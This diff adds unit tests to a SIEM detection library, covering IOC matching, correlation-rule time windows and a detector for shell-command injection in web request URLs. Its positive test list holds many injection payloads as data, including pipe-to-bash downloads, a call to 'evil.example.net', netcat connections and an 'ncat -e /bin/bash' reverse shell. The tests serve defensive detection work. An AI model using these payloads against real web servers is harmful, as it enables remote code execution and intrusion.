+    const mitigation = {
+      rule_name: 'waf-orders-sqli',
+      target_scope: 'api.northwind.example/api/v1/orders',
+      rule_mode: 'audit_only' as const,
+      deployed_at: '2026-12-26T00:00:00.000Z',
+    };
+    const now = new Date('2026-12-28T00:00:00.000Z');
+    const plain = parseSiemBatch(lines).events;
+    const listed = applySiemIocMatches(
+      plain,
+      matchSiemIocs(plain, [
+        {
+          ioc_type: 'cidr',
+          ioc_value: '203.0.113.0/24',
+          severity: 'critical',
+          confidence: 90,
+          source: 'northwind-feed',
+        },
+        {
+          ioc_type: 'domain',
+          ioc_value: 'api.northwind.example',
+          severity: 'critical',
+          confidence: 90,
+          source: 'northwind-feed',
+        },
+      ])
+    );
+    for (const [i, ev] of listed.entries()) {
+      expect(ev.severity).toBe(plain[i]!.severity);
+      expect(ev.tags).toEqual([...plain[i]!.tags, 'ioc_hit_inbound']);
+    }
+    const report = analyzeWafMitigationTelemetry(mitigation, listed, { now });
+    expect(report.promotion_readiness).toBe('needs_tuning');
+    expect(report).toEqual(analyzeWafMitigationTelemetry(mitigation, plain, { now }));
+  });
+
+  it('keeps a match on an event that already has the maximum number of tags', () => {
+    const [event] = parseSiemBatch([
+      JSON.stringify({
+        RayID: 'full',
+        EdgeStartTimestamp: '2026-12-27T12:00:00Z',
+        ClientIP: '203.0.113.7',
+        EdgeResponseStatus: 200,
+      }),
+    ]).events;
+    const full = { ...event!, tags: Array.from({ length: 32 }, (_, i) => `tag-${i}`) };
+    const [marked] = applySiemIocMatches(
+      [full],
+      matchSiemIocs(
+        [full],
+        [
+          {
+            ioc_type: 'ip',
+            ioc_value: '203.0.113.7',
+            severity: 'high',
+            confidence: 90,
+            source: 'northwind-feed',
+          },
+        ]
+      )
+    );
+    expect(marked!.tags).toHaveLength(32);
+    expect(marked!.tags).toContain('ioc_hit_inbound');
+  });
 });
 
 describe('cross-layer attack-story correlator & behavioral ML adapter', () => {
@@ -1256,6 +2057,7 @@ describe('siemRecords TableRecords & fuzz/ReDoS resilience', () => {
       distinct_actors: 10,
       distinct_src_ips: 85,
       updated_at: now,
+      first_arrived_at: null,
     });
     expect(rollup.source_name).toEqual({ untrusted: true, text: 'cloudflare_waf' });
 
@@ -1359,6 +2161,107 @@ describe('siemRecords TableRecords & fuzz/ReDoS resilience', () => {
     const iocElapsedMs = performance.now() - iocStart;
     expect(bulkHits).toHaveLength(1);
     expect(iocElapsedMs).toBeLessThan(150);
+  });
+
+  it('reports one match per hour of the first event for each group', () => {
+    const event = (at: string, action: string): NormalizedSiemEvent => ({
+      observed_at: `2026-12-15T${at}.000Z`,
+      source_type: 'app_activity',
+      source_name: 'demo',
+      category: 'demo',
+      action,
+      outcome: 'success',
+      severity: 'info',
+      actor: 'ops@example.com',
+      tags: [],
+      indicators: [],
+      mitre_techniques: [],
+      attrs: {},
+      raw_digest: createHash('sha256').update(`${at} ${action}`).digest('hex'),
+    });
+    const rule = (definition: SiemCorrelationRule['definition']): SiemCorrelationRule => ({
+      rule_key: 'custom:per_hour',
+      title: 'Per hour',
+      description: 'Per hour.',
+      severity: 'low',
+      enabled: true,
+      builtin: false,
+      mitre_techniques: [],
+      definition,
+    });
+    const starts = (events: NormalizedSiemEvent[], definition: SiemCorrelationRule['definition']) =>
+      evaluateSiemRules(events, [compileSiemRule(rule(definition))])
+        .map((match) => match.first_seen_at.slice(11, 19))
+        .sort();
+    const threshold = {
+      mode: 'threshold' as const,
+      where: [{ field: 'action', equals: 'read' }],
+      group_by: ['actor'],
+      window_seconds: 300,
+      threshold: 2,
+    };
+    const reads = [
+      '10:50:00',
+      '10:50:10',
+      '10:50:20',
+      '10:55:30',
+      '10:55:40',
+      '11:20:00',
+      '11:20:10',
+    ];
+    expect(
+      starts(
+        reads.map((at) => event(at, 'read')),
+        threshold
+      )
+    ).toEqual(['10:50:00', '11:20:00']);
+
+    const hourly = { ...threshold, window_seconds: 3600, threshold: 1 };
+    const steady = ['10:05:00', '10:55:00', '11:45:00', '11:50:00', '12:40:00'];
+    const matched = starts(
+      steady.map((at) => event(at, 'read')),
+      hourly
+    );
+    expect(matched.map((at) => at.slice(0, 2))).toEqual(['10', '11', '12']);
+    const distinct = {
+      ...threshold,
+      window_seconds: 3600,
+      distinct_field: 'target',
+      distinct_threshold: 2,
+    };
+    const targets = ['a', 'b', 'c', 'c', 'd'];
+    const acrossHour = ['10:58:00', '10:59:00', '11:01:00', '11:02:00', '11:03:00'];
+    const seen = acrossHour.map((at, i) => ({ ...event(at, 'read'), target: targets[i] }));
+    expect(starts(seen.slice(0, 4), distinct)).toEqual(['10:58:00']);
+    expect(starts(seen, distinct)).toEqual(['10:58:00', '11:01:00']);
+    const twoHours = { ...distinct, window_seconds: 7200 };
+    const spread = ['10:45:00', '10:50:00', '11:30:00', '12:30:00'];
+    const visits = spread.map((at, i) => ({ ...event(at, 'read'), target: `host-${i}` }));
+    expect(starts(visits, twoHours)).toEqual(['10:45:00', '11:30:00']);
+
+    const sequence = {
+      mode: 'sequence' as const,
+      group_by: ['actor'],
+      window_seconds: 300,
+      steps: [
+        { where: [{ field: 'action', equals: 'probe' }], min_count: 1 },
+        { where: [{ field: 'action', equals: 'hit' }], min_count: 1 },
+      ],
+    };
+    expect(
+      starts(
+        [
+          event('10:50:00', 'probe'),
+          event('10:51:00', 'hit'),
+          event('10:52:00', 'probe'),
+          event('10:53:00', 'hit'),
+          event('11:20:00', 'probe'),
+          event('11:21:00', 'hit'),
+          event('11:40:00', 'hit'),
+        ],
+        sequence
+      )
+    ).toEqual(['10:50:00', '11:20:00']);
   });
 
   it('evaluates SIEM sequence rules in O(N) linear time against 10,000 adversarial events without CPU DoS', () => {
@@ -1980,5 +2883,282 @@ describe('siemRecords TableRecords & fuzz/ReDoS resilience', () => {
       baseline: { known_networks: ['20010db8abcd::/48'] },
     });
     expect(legacyMalformed.feature_vector[novelIdx]).toBe(1);
+  });
+});
+
+describe('HTTP shell_command tagging and siem:web_shell_commands_answered', () => {
+  const longBase64Session =
+    '/account?session=' + 'YWJjZGVmZ2hpamtsbW5vcHFyc3R1dnd4eXowMTIzNDU2Nzg5+/'.repeat(4) + '==';
+
+  const MUST_TAG_SHELL_COMMAND: readonly string[] = [
+    '/page?x=echo+aWQK+|+bash',
+    '/page?x=cat+a.txt|sh',
+    '/page?x=echo%20aWQ%3D%20%7C%20base64%20-d%20%3E%20/tmp/.a%3B%20python3%20/tmp/.a',
+    '/page?x=curl%20-s%20https://example.net/a%20%7C%20sudo%20bash',
+    '/page?x=cd%20/tmp%20%26%26%20curl%20-k%20https://example.net/x%20-o%20y',
+    '/page?x=ls%20-la%20/tmp%3B%20cat%20/etc/hosts',
+    "/page?x=bash%20-c%20'id'",
+    '/page?x=id%3Buname%20-a',
+    '/page?x=1;id%0d%0a',
+    '/page?x=echo+aWQK|bash%0d%0a',
+    '/page?x=1%0d%0awhoami%0d%0a',
+    '/page?x=1;curl+evil.example.net/p.sh',
+    '/page?x=1;wget+203.0.113.50/a',
+    '/page?x=1;nc+203.0.113.50+4444',
+    '/page?x=1;chmod+777+a.sh',
+    '/page?x=1;python3+exploit.py',
+    '/page?x=1;ncat+-e+/bin/bash+203.0.113.50+4444',
+    '/page?x=1;/bin/cat+/etc/hosts',
+    '/page?x=bash%20-c%20id',
+    '/api?a=it`s&b=`id`',
+    '/api?ip=192.0.2.1;id&port=80',
+    '/api/ping?host=localhost&&id',
+    '/api/ping?host=localhost%7C%7Cid',
+    '/page?x=1;/usr/local/bin/id',
+    '/page?x=1;ncat+203.0.113.50+4444',
+    '/page?x=1;chmod+u+x+shell.sh',
+    '/page?x=1;chmod%20u%2Bx%20shell.sh',
+    '/page?x=1;python3+sub/exploit.py',
+    '/page?x=curl%20-s%20https://example.net/a%202%3E%261%20%7C%20sh',
+    '/page?x=echo%20aWQK%20%7C%20base64%20-d%20%7C%20bash',
+    '/api/run?q=echo%2520aWQK%2520%257C%2520base64%2520--decode%2520%257C%2520SH',
+    '/search?q=curl+-fsSL+https://example.com/init.sh+|+sh',
+    '/api/fetch?u=wget%20-qO-%20http://example.net/p%20%7C%20dash',
+    '/upload?x=echo+YWJj+|+base64+--decode+|+tee+/tmp/out',
+    '/api/v1/export;whoami',
+    '/cgi-bin/%2Fbin%2Fsh%20-c%20id',
+    '/api/check?host=$(uname%20-a)',
+    '/api/check?host=%60id%60',
+    '/api/exec?p=/bin/sh+-c+whoami',
+    '/api/ping?host=192.0.2.1;%20id',
+    '/api/ping?host=192.0.2.1%20%26%26%20uname%20-a',
+    '/api/run?x=1;python3+-c+import+os',
+    '/api/run?x=1%7Cperl%20-e%20system',
+    '/api/run?x=1%26%26php%20-r%201',
+    '/api/run?x=1%0Azsh',
+  ];
+
+  const MUST_NOT_TAG_SHELL_COMMAND: readonly string[] = [
+    '/search?q=how+to+use+bash',
+    '/items?tags=a|shirts',
+    '/search?q=curly+hair;+ideas',
+    '/docs/base64-decode',
+    '/download?file=install.sh',
+    '/blog/python-vs-perl',
+    '/go?redirect=/shop/bash-guide',
+    '/items?ids=1;2;3',
+    '/search?q=id;name',
+    '/search?q=R%26D+%26%26+sales',
+    '/cart?price=$(20)',
+    longBase64Session,
+    '/search?a=%zz&b=%&c=%c0%af',
+    '/search?x=%25c0%25af&y=%2%20ok&z=%',
+    '/search?q=base64+-d+flag+reference',
+    '/search?q=base64+--decode+examples',
+    '/docs?q=curl+and+wget+comparison',
+    '/items?tags=foo|bashful',
+    '/items?tags=foo|pythonic',
+    '/items?filter=a;id=42',
+    '/items?filter=a;id_number',
+    '/items?filter=a;bash-completion',
+    '/items?tpl=$(price)+$(total)',
+    '/docs?q=`hello+world`',
+    '/docs?q=`foo`+id+`bar`',
+    '/items?fields=name|id&sort=asc',
+    '/search?q=cats;+cat+food',
+    '/docs/usr/bin/sh',
+    '/api/v1/items?a=1&id=99&sh=true&bash=yes',
+    '/items?images=node:22|php:8.3',
+    '/items?q=a;bash/guide',
+    '/items?q=$(id/foo)',
+    '/items?tags=foo|sh',
+    '/jobs?skills=java|python|perl',
+    '/jobs?langs=php;python;go',
+    '/jobs?shells=bash;zsh;sh',
+    '/search?q=python;+perl;+php+jobs',
+    '/search?q=sh+|+bash+comparison',
+    '/search?q=curl+|+bash+is+a+bad+idea',
+    '/search?q=men;+id+cards',
+    '/search?q=host+name;+hostname+lookup',
+    '/theme?css=a{b:c};id{d:e}',
+    '/docs?q=curl+-k+option',
+    '/items?fields=name;id&sort=asc',
+    '/api/export?columns=name;email;id',
+    '/api/servers?fields=ip;hostname;region',
+    '/items?filter=a;id-number',
+    '/items?filter=a;hostname-prod',
+    '/items?filter=a;pwd-reset',
+    '/items?filter=a;uname-sort',
+    '/search?q=cat+food|bash-completion',
+    '/jobs?q=prev+role&skills=java|sh',
+    '/items?q=attr+value&lang=en|sh',
+    '/items?q=my+cat+photo&tags=a|bash',
+    '/search?q=echo+dot&tags=a|sh',
+    '/api?a=it`s&b=id&c=`x`',
+    '/items?fields=field1;id&p=1',
+    '/api/export?cols=col2;hostname;col3',
+    '/go?next=/search?q=cat%20food%26tags=a|sh',
+    '/search?q=cat+food;tags=a|sh',
+    '/search?q=echo+chamber;lang=en|bash',
+  ];
+
+  function makeNginxJsonLine(
+    uri: string,
+    opts: {
+      observedAt?: string;
+      srcIp?: string;
+      host?: string;
+      status?: number;
+      wafAction?: string;
+    } = {}
+  ): string {
+    return JSON.stringify({
+      time_iso8601: opts.observedAt ?? '2026-12-28T12:00:00Z',
+      remote_addr: opts.srcIp ?? '198.51.100.42',
+      host: opts.host ?? 'app.northwind.example',
+      request_method: 'GET',
+      request_uri: uri,
+      status: opts.status ?? 200,
+      ...(opts.wafAction ? { waf_action: opts.wafAction } : {}),
+    });
+  }
+
+  it('tags every shell command request with shell_command, rce, and attack', () => {
+    expect(MUST_TAG_SHELL_COMMAND.length).toBeGreaterThanOrEqual(12);
+    for (const uri of MUST_TAG_SHELL_COMMAND) {
+      const parsed = parseSiemLine(makeNginxJsonLine(uri));
+      expect(parsed.ok, uri).toBe(true);
+      if (!parsed.ok) continue;
+      expect(parsed.event.tags, uri).toContain('shell_command');
+      expect(parsed.event.tags, uri).toContain('rce');
+      expect(parsed.event.tags, uri).toContain('attack');
+    }
+  });
+
+  it('does not tag harmless requests or malformed escapes as shell_command', () => {
+    expect(MUST_NOT_TAG_SHELL_COMMAND.length).toBeGreaterThanOrEqual(20);
+    for (const uri of MUST_NOT_TAG_SHELL_COMMAND) {
+      const parsed = parseSiemLine(makeNginxJsonLine(uri));
+      expect(parsed.ok, uri).toBe(true);
+      if (!parsed.ok) continue;
+      expect(parsed.event.tags, uri).not.toContain('shell_command');
+      if (uri === longBase64Session) {
+        expect(parsed.event.http_path).toContain('YWJjZGVm');
+      }
+      if (uri === '/items?tags=a|shirts') {
+        expect(parsed.event.tags).not.toContain('rce');
+        expect(parsed.event.tags).not.toContain('attack');
+      }
+    }
+  });
+
+  it('respects the 1024-character path limit without tagging trailing content past the bound', () => {
+    const beyondBound = '/page?pad=' + 'a'.repeat(1030) + ';id';
+    const parsed = parseSiemLine(makeNginxJsonLine(beyondBound));
+    expect(parsed.ok).toBe(true);
+    if (parsed.ok) {
+      expect(parsed.event.tags).not.toContain('shell_command');
+    }
+  });
+
+  it('classifies 1024-character adversarial repetitions in linear time well under 50 ms', () => {
+    for (const unit of ['|', ';', '`', '$(', 'base64 ']) {
+      const payload = '/' + unit.repeat(Math.ceil(1024 / unit.length)).slice(0, 1023);
+      const line = makeNginxJsonLine(payload);
+      const start = performance.now();
+      const parsed = parseSiemLine(line);
+      const elapsedMs = performance.now() - start;
+      expect(parsed.ok, unit).toBe(true);
+      expect(elapsedMs, unit).toBeLessThan(50);
+    }
+  });
+
+  it('fires siem:web_shell_commands_answered once for 3 answered commands and stays quiet otherwise', () => {
+    const compiled = BUILTIN_SIEM_RULES.map(compileSiemRule);
+    const rule = BUILTIN_SIEM_RULES.find((r) => r.rule_key === 'siem:web_shell_commands_answered');
+    expect(rule).toBeDefined();
+    expect(rule?.severity).toBe('high');
+    expect(rule?.mitre_techniques).toEqual(['T1505.003', 'T1059.004']);
+
+    const commands = [
+      '/page?x=echo%20aWQK%20%7C%20base64%20-d%20%7C%20bash',
+      '/api/ping?host=192.0.2.1;%20id',
+      '/api/check?host=$(uname%20-a)',
+    ];
+
+    const run = (lines: readonly string[]) =>
+      evaluateSiemRules(parseSiemBatch(lines).events, compiled).filter(
+        (m) => m.rule_key === 'siem:web_shell_commands_answered'
+      );
+
+    const answeredThree = run(
+      commands.map((uri, i) =>
+        makeNginxJsonLine(uri, {
+          observedAt: `2026-12-28T12:0${i}:00Z`,
+          status: 200 + i,
+        })
+      )
+    );
+    expect(answeredThree).toHaveLength(1);
+    expect(answeredThree[0]?.severity).toBe('high');
+    expect(answeredThree[0]?.mitre_techniques).toEqual(['T1505.003', 'T1059.004']);
+    expect(answeredThree[0]?.event_count).toBe(3);
+
+    const answeredTwo = run(
+      commands.slice(0, 2).map((uri, i) =>
+        makeNginxJsonLine(uri, {
+          observedAt: `2026-12-28T12:0${i}:00Z`,
+          status: 200,
+        })
+      )
+    );
+    expect(answeredTwo).toHaveLength(0);
+
+    const scanner403 = run(
+      commands.map((uri, i) =>
+        makeNginxJsonLine(uri, {
+          observedAt: `2026-12-28T12:0${i}:00Z`,
+          status: i === 2 ? 404 : 403,
+        })
+      )
+    );
+    expect(scanner403).toHaveLength(0);
+
+    const blockedThree = run(
+      commands.map((uri, i) =>
+        makeNginxJsonLine(uri, {
+          observedAt: `2026-12-28T12:0${i}:00Z`,
+          status: 200,
+          wafAction: 'block',
+        })
+      )
+    );
+    expect(blockedThree).toHaveLength(0);
+
+    const twoSources = run(
+      commands.map((uri, i) =>
+        makeNginxJsonLine(uri, {
+          observedAt: `2026-12-28T12:0${i}:00Z`,
+          srcIp: i < 2 ? '198.51.100.42' : '203.0.113.19',
+          status: 200,
+        })
+      )
+    );
+    expect(twoSources).toHaveLength(0);
+
+    const plainAccessLog = run(
+      commands.map(
+        (uri, i) =>
+          `198.51.100.42 - - [28/Dec/2026:12:0${i}:00 +0000] "GET ${uri} HTTP/1.1" 200 512 "-" "-"`
+      )
+    );
+    expect(plainAccessLog).toHaveLength(1);
+
+    const outsideWindow = run([
+      makeNginxJsonLine(commands[0]!, { observedAt: '2026-12-28T12:00:00Z', status: 200 }),
+      makeNginxJsonLine(commands[1]!, { observedAt: '2026-12-28T12:05:01Z', status: 200 }),
+      makeNginxJsonLine(commands[2]!, { observedAt: '2026-12-28T12:10:02Z', status: 200 }),
+    ]);
+    expect(outsideWindow).toHaveLength(0);
   });
 });
